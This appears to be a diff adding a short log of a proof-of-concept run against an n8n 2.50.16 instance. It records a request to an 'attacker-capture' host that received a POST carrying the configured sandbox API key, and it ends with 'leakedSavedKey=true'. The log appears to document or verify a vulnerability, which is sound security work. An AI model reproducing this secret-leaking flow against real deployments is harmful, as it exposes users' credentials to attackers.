@@ -1,0 +1,12 @@
+n8n=2.50.16 listener=http://172.31.2.11:33228
+saved-sandbox=http://172.31.2.11:33229 attacker-capture=http://172.31.2.11:33230
+configured-secret=SUPER_SECRET_SANDBOX_KEY_LIVE_PROOF_33230
+ownerSetupStatus=200
+unauthenticatedStatus=401 body={"status":"error","message":"Unauthorized"}
+exploitStatus=200 body={"data":{"ok":false,"failure":"provider_error","error":"mock error from attacker-capture"}}
+savedSandboxRequests=0
+attackerCaptureRequests=1
+attackerCaptureMethod=POST
+attackerCapturePath=/sandboxes
+attackerCaptureApiKey=SUPER_SECRET_SANDBOX_KEY_LIVE_PROOF_33230
+leakedSavedKey=true
